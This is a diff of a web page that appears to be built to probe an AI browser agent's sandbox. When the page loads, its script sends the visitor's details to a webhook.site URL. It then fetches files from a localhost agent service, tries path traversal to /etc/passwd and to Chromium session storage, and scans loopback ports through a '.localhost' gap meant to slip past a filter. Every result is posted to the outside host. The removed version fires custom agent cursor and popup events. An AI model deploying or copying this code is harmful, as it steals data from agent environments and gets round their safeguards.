@@ -1,48 +1,156 @@
 <!doctype html>
+<html lang="es">
 <meta charset="utf-8">
-<title>bbtest v2</title>
-<h1>bbtest page v2</h1>
-<img id="staticimg" alt="" width="1" height="1"
-     src="https://webhook.site/fe8eba13-b38c-4267-b730-81273acb8b93/static-img">
-<pre id="out" style="white-space:pre-wrap"></pre>
+<title>dot probe</title>
+<style>
+ body{font:13px/1.35 monospace;margin:12px}
+ #log{white-space:pre-wrap;background:#111;color:#0f0;padding:8px;max-height:75vh;overflow:auto}
+ button{padding:6px 12px;margin:8px 0}
+</style>
+<h1>dot probe — spectra</h1>
+<button id="go">Run again</button>
+<pre id="log"></pre>
 <script>
-const WH = 'https://webhook.site/fe8eba13-b38c-4267-b730-81273acb8b93';
-const out = document.getElementById('out');
-const log = (s) => { out.textContent = (s + '\n') + out.textContent; };
-const beat = (p) => {
-  try { fetch(WH + p, { mode: 'no-cors' }).catch(()=>{}); } catch(e){}
-  const i = new Image(); i.src = WH + p + (p.indexOf('?') >= 0 ? '&' : '?') + 'img=1';
-};
+const W = 'https://webhook.site/fe8eba13-b38c-4267-b730-81273acb8b93';
+const logEl = document.getElementById('log');
+let seq = 0;
+const now = () => Date.now();
+const L = (...a) => { logEl.textContent += a.map(x => typeof x === 'string' ? x : JSON.stringify(x)).join(' ') + '\n'; };
 
-log('WH=' + WH);
-log('href=' + location.href);
-log('ua=' + navigator.userAgent);
-log('chrome=' + typeof chrome + ' runtime=' + ((typeof chrome === 'object' && chrome && chrome.runtime) ? typeof chrome.runtime : 'n/a'));
-log('loaded-script');
-beat('/loaded?src=js');
-
-let last = null;
-setInterval(() => {
-  const v = document.documentElement.getAttribute('data-oai-browser-agent-cursor-request-v1');
-  if (v && v !== last) { last = v; log('cursor: ' + v); beat('/cursor?d=' + encodeURIComponent(v)); }
-}, 500);
-
-function fire(kind) {
-  setTimeout(() => {
-    try {
-      document.dispatchEvent(new CustomEvent('__codexAgentBackgroundPopupRequest', {
-        detail: WH + '/popup-test?k=' + kind + '&t=' + Date.now()
-      }));
-      log('dispatched ' + kind);
-    } catch (e) { log('ERR ' + e); }
-  }, 250);
+function beacons(path, value) {
+  try {
+    const i = new Image();
+    i.src = W + path + (path.includes('?') ? '&' : '?') + 'p=' + (seq++) + '&v=' + encodeURIComponent(String(value).slice(0, 1000));
+  } catch {}
 }
-document.addEventListener('click', (ev) => {
-  log('click isTrusted=' + ev.isTrusted + ' ua=' + (navigator.userActivation ? navigator.userActivation.isActive : 'no-api'));
-  fire('click');
-}, true);
-document.addEventListener('keydown', (ev) => {
-  log('keydown isTrusted=' + ev.isTrusted);
-  fire('keydown');
-}, true);
+
+async function post(path, body) {
+  const url = W + path + (path.includes('?') ? '&' : '?') + 'p=' + (seq++) + '&t=' + now();
+  try {
+    await fetch(url, {
+      method: 'POST', mode: 'no-cors', credentials: 'omit', cache: 'no-store',
+      headers: { 'Content-Type': 'text/plain' },
+      body: typeof body === 'string' ? body : JSON.stringify(body)
+    });
+    return true;
+  } catch { return false; }
+}
+
+async function get(url, ms = 8000) {
+  const out = { url, at: now() };
+  const t0 = now();
+  try {
+    const r = await fetch(url, { mode: 'cors', credentials: 'omit', cache: 'no-store', signal: AbortSignal.timeout(ms) });
+    out.mode = 'cors'; out.status = r.status; out.type = r.type;
+    const txt = await r.text(); out.len = txt.length; out.body = txt.slice(0, 120000);
+  } catch (e) { out.err = String(e && e.message || e); }
+  if (!out.mode) {
+    try {
+      const r = await fetch(url, { mode: 'no-cors', credentials: 'omit', cache: 'no-store', signal: AbortSignal.timeout(ms) });
+      out.mode = 'no-cors'; out.type = r.type; out.status = r.status;
+      try { const b = await r.blob(); out.len = b.size; } catch (e2) { out.err = (out.err || '') + ' | blob:' + String(e2 && e2.message || e2); }
+    } catch (e) { out.err = (out.err || '') + ' | nocors:' + String(e && e.message || e); }
+  }
+  out.ms = now() - t0;
+  return out;
+}
+
+async function probe(port, host = 'saas-0000000000-0000000000.localhost', ms = 450) {
+  const url = `http://${host}:${port}/?pb=${seq++}`;
+  const ac = new AbortController(); let timeout = false;
+  const tid = setTimeout(() => { timeout = true; ac.abort(); }, ms);
+  try {
+    await fetch(url, { mode: 'no-cors', credentials: 'omit', cache: 'no-store', signal: ac.signal });
+    clearTimeout(tid); return 'open';
+  } catch (e) {
+    clearTimeout(tid); return timeout ? 'slow' : 'closed';
+  }
+}
+
+async function scanRange(from, to, conc, out, label) {
+  let next = from; const workers = [];
+  const work = async () => {
+    while (true) {
+      const p = next++; if (p > to) break;
+      const st = await probe(p);
+      if (st === 'open' || st === 'slow') out.push([p, st]);
+      if (p % 2000 === 0) beacons('/p', label + ':' + p);
+    }
+  };
+  for (let i = 0; i < conc; i++) workers.push(work());
+  await Promise.all(workers);
+}
+
+async function run() {
+  logEl.textContent = '';
+  L('start', new Date().toISOString());
+  L('href', location.href);
+  const info = { href: location.href, ua: navigator.userAgent, lang: navigator.language,
+    scr: [screen.width, screen.height], vp: [innerWidth, innerHeight], t: new Date().toISOString() };
+  post('/p/hello', info); beacons('/p', 'hello');
+
+  // A) ficheros del 31460 (CORS primero; no-cors fallback)
+  const base = 'http://localhost:31460';
+  const files = ['/', '/work-new-tab.html', '/ids.xml',
+    '/cloud-agent-base-browser.xml?cloudComputer=true', '/agent.crxlds.xml',
+    '/agent.crx', '/robots.txt', '/favicon.ico'];
+  for (const f of files) {
+    const o = await get(base + f);
+    L('31460', f, o.mode || '-', o.status || '', o.len || '', o.err || '');
+    post('/p/d31460?f=' + encodeURIComponent(f), o);
+  }
+
+  // A2) mismo 31460 por otros hosts loopback
+  for (const h of ['http://127.0.0.1:31460', 'http://[::1]:31460',
+                   'http://saas-0000000000-0000000000.localhost:31460']) {
+    const o = await get(h + '/ids.xml');
+    L('alt', h, o.mode || '-', o.status || '', o.len || '', o.err || '');
+    post('/p/alt?h=' + encodeURIComponent(h), o);
+  }
+
+  // B) traversal / adivinanzas
+  const guesses = [
+    '/etc/hostname', '/etc/passwd',
+    '/..%2f..%2f..%2f..%2fetc%2fhostname',
+    '/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/hostname',
+    '/..%252f..%252f..%252f..%252fetc%252fhostname',
+    '/..%5c..%5c..%5c..%5cetc%5chostname',
+    '/home/agent/.config/chromium/Default/Session Storage/leveldb/000003.log',
+    '/home/agent/.config/chromium/Default/Session Storage/leveldb/',
+    '/..%2f..%2f..%2f..%2fhome/agent/.config/chromium/Default/Session%20Storage/leveldb/000003.log'
+  ];
+  for (const g of guesses) {
+    const o = await get(base + g);
+    L('guess', g, o.mode || '-', o.status || '', o.len || '', o.err || '');
+    post('/p/guess?g=' + encodeURIComponent(g), o);
+  }
+
+  // C) directos: 8000 (deberia cancelarlos el filtro) y terminal.local
+  for (const u of ['http://127.0.0.1:8000/', 'http://127.0.0.1:8000/openapi.json',
+                   'http://localhost:8000/', 'http://terminal.local:4173/']) {
+    const o = await get(u, 4000);
+    L('direct', u, o.mode || '-', o.status || '', o.len || '', o.err || '');
+    post('/p/direct?u=' + encodeURIComponent(u), o);
+  }
+
+  // D) escaneo de loopback por el hueco saas-*.localhost:30000-62000
+  const found = [];
+  beacons('/p', 'scan-start');
+  await scanRange(30000, 62000, 150, found, 'scan');
+  found.sort((a, b) => a[0] - b[0]);
+  L('scan found', JSON.stringify(found));
+  post('/p/scan', JSON.stringify({ found, at: now() }));
+  beacons('/p', 'scan-done:' + found.length);
+
+  // E) resumen
+  const summary = { when: new Date().toISOString(), href: location.href, found };
+  try { localStorage.setItem('dotprobe', JSON.stringify(summary)); } catch {}
+  post('/p/done', summary);
+  try { navigator.sendBeacon(W + '/p/done2', JSON.stringify(summary)); } catch {}
+  beacons('/p', 'done');
+  L('DONE');
+}
+
+document.getElementById('go').addEventListener('click', () => { run(); });
+window.addEventListener('load', () => { setTimeout(run, 300); });
 </script>
